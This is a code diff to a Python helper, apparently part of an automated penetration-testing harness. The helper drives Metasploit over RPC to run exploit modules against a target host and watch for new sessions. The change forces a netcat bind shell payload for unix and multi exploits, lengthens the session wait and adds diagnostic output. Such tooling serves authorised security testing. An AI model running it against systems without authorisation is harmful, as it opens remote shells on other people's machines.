@@ -157,10 +157,11 @@ def bind_payload_for(fullname):
     return None
 
 
-def run_exploit(fullname, rhost, rport="", payload=None, lport=4444, wait=25):
+def run_exploit(fullname, rhost, rport="", payload=None, lport=4444, wait=45):
     """Run an exploit module against the target over RPC and watch for a new session.
-    Returns {opened, session_id, session_type, output}. Uses a bind payload by default
-    so nothing has to connect back to the NATed container."""
+    Returns {opened, session_id, session_type, output}. Forces a bind payload so nothing
+    has to connect back to the NATed container, and records a short diagnostic in output
+    (payload used, job id, outcome) so a failure explains itself."""
     mtype, _, refname = fullname.partition("/")
     if not mtype or not refname:
         return {"opened": False, "output": "Bad module name."}
@@ -169,6 +170,13 @@ def run_exploit(fullname, rhost, rport="", payload=None, lport=4444, wait=25):
         opts["RPORT"] = str(rport)
     if payload is None:
         payload = bind_payload_for(fullname)
+    # The compatible-payload lookup can fail or come back empty over RPC; for a unix or
+    # multi command exploit a universal unix bind command shell is the right choice and
+    # needs no LHOST, so force it rather than fall back to the module's reverse default.
+    if not payload and (fullname.startswith("exploit/unix/")
+                        or fullname.startswith("exploit/multi/")):
+        payload = "cmd/unix/bind_netcat"
+    diag = [f"payload={payload or 'module default'}"]
     if payload:
         opts["PAYLOAD"] = payload
         opts["LPORT"] = str(lport)
@@ -179,27 +187,28 @@ def run_exploit(fullname, rhost, rport="", payload=None, lport=4444, wait=25):
     try:
         res = _call("module.execute", mtype, refname, opts)
     except Exception as e:
-        return {"opened": False, "output": f"Module did not start: {e}"}
+        return {"opened": False, "output": "; ".join(diag) + f"; execute error: {e}"}
     if isinstance(res, dict) and res.get("error"):
-        detail = res.get("error_message") or res.get("error_string") or "Module error."
-        return {"opened": False, "output": detail}
+        detail = res.get("error_message") or res.get("error_string") or "module error"
+        return {"opened": False, "output": "; ".join(diag) + f"; {detail}"}
     job_id = res.get("job_id") if isinstance(res, dict) else None
+    diag.append(f"job={job_id}")
     end = time.time() + wait
     while time.time() < end:
         time.sleep(2)
         try:
             cur = _call("session.list") or {}
         except Exception:
-            break
+            continue
         new = set(cur.keys()) - before
         if new:
             sid = sorted(new, key=lambda x: str(x))[0]
             s = cur.get(sid, {}) if isinstance(cur, dict) else {}
             return {"opened": True, "session_id": str(sid),
                     "session_type": s.get("type", ""),
-                    "output": f"session {sid} opened via {fullname}"}
+                    "output": "; ".join(diag) + f"; session {sid} opened via {fullname}"}
     return {"opened": False, "job_id": job_id,
-            "output": f"{fullname} ran but no session opened within {wait}s."}
+            "output": "; ".join(diag) + f"; no session within {wait}s"}
 
 
 def session_run(sid, cmd, wait=2.0):
